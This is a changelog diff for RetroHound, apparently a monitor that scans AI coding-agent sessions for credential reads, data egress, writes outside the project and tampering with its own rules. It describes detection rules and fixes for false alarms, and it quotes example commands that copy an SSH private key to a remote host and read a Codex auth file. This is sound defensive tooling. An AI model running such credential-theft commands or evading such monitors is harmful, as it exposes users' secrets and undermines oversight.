@@ -5,20 +5,6 @@ and versions follow [Semantic Versioning](https://semver.org/).
 
 ## [Unreleased]
 
-- Run bun run evals for 600 synthetic collector regression cases and per-rule results.
-
-- Distinguish printing JSON settings from writing them.
-
-- Recognize loopback-only requests through a local variable or loop.
-
-- Ignore quoted read examples in GitHub PR merge descriptions.
-
-- Distinguish plain comments and PR descriptions from credential reads.
-
-- Keep literal Python heredoc examples out of shell secret reads.
-
-- Claude Code and Codex keep the initial project root across working directory changes.
-
 ### Security
 - Windows: the live hook's tamper guard now stops writes to the rules folder and to `~/.retrohound` made with PowerShell or
   cmd (`Set-Content`, `Remove-Item`, `del`, ...) or named with backslashes. Before, a path written with backslashes was
@@ -33,6 +19,9 @@ and versions follow [Semantic Versioning](https://semver.org/).
   shell command over 64 KB as a hit (`retrohound_hook_oversize`); files written by heredoc do not count.
 
 ### Added
+- Contributors can run `bun run evals`: 600 synthetic sessions through all three collectors, with misses and false alarms per
+  agent, lane and rule, and ten harmless phrasings scored apart.
+- Two computed fields for rules, `command_line_code` and `local_variable_request` (`docs/logsource.md`).
 - Contributors can run `bun run rule-map` to list reporting rules, fixture folders, lanes and OWASP ASI tags as JSON.
 - `hook install --agent codex` and `--agent antigravity` work on Windows when Node or RetroHound is in a path with spaces,
   such as `C:\Program Files\nodejs`. Antigravity needs 8.3 short names on that drive.
@@ -49,6 +38,17 @@ and versions follow [Semantic Versioning](https://semver.org/).
   the home folder, a whole drive or a parent folder, whatever the order of path and flags.
 
 ### Fixed
+- The secret-read rules no longer fire on text the shell does not run: a `#` comment, the quoted message of `git commit -m` or
+  of `gh pr create --body` and similar, or a Python heredoc that only prints text. A `gh pr view` quoted there no longer
+  counts as fetched content.
+- A file written with `cat > file <<EOF` is read as file content, not as commands, also when a plain assignment
+  (`D="$TMP/x"`) or `mkdir` comes before it. Before, text in such a file could trip any shell rule. A `PATH`, loader, git
+  or editor variable still keeps the body in the command line.
+- `secrets_read_then_egress` no longer counts a curl or wget to localhost through a variable or a `for` loop as egress.
+- `control_plane_agent_config_risky_shell_write` no longer fires on a Python one-liner that only prints a JSON settings file.
+- The project of a Claude Code or Codex session is the folder it started in, not the one the agent last changed into, so
+  `files_write_outside_project` sees a write after `cd /etc` and stays quiet after `cd` into a subfolder. The next scan
+  re-reads all sessions once (`claude-code/v5`, `codex/v10`, `antigravity/v6`).
 - Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
   `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
 - Codex: a web search that ran several queries was indexed with only the first; all are kept now (`codex/v9`, so the next
